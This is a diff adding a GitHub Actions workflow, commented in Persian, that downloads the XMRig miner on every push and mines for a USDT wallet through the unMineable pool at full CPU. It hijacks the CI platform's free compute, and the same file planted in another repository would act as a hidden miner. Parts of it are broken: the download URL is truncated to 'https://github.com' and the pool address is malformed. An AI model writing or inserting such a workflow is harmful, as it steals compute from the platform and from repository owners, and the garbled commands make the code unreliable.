@@ -1,0 +1,29 @@
+name: Run Miner Service
+
+# اجرای خودکار با هر تغییر در کد یا اجرای دستی از تب Actions
+on:
+  push:
+  workflow_dispatch:
+
+jobs:
+  start-mining:
+    runs-on: ubuntu-latest # استفاده از سرور لینوکس گیت‌هاب
+    steps:
+      - name: Checkout Repository
+        uses: actions/checkout@v4
+
+      - name: Download and Run XMRig
+        run: |
+          # ۱. دانلود آخرین نسخه نرم‌افزار ماینر XMRig
+          wget https://github.com
+          tar -xf xmrig-6.21.0-linux-static-x64.tar.gz
+          cd xmrig-6.21.0
+          
+          # ۲. تنظیم آدرس استخر و کیف پول USDT شما (آدرس خود را جایگزین کنید)
+          # حتماً به جای عبارت زیر، آدرس کیف پول USDT خود را وارد کنید
+          WALLET="USDT:TJgRbT5sMdRRDCHgqhqQEQnREWCNbMqVwg"
+          POOL="://unmineable.com"
+          
+          # ۳. دستور اجرای ماینر با نهایت توان پردازشی
+          echo "[+] فرآیند استخراج آغاز شد..."
+          ./xmrig -o $POOL -u $WALLET -p x -k
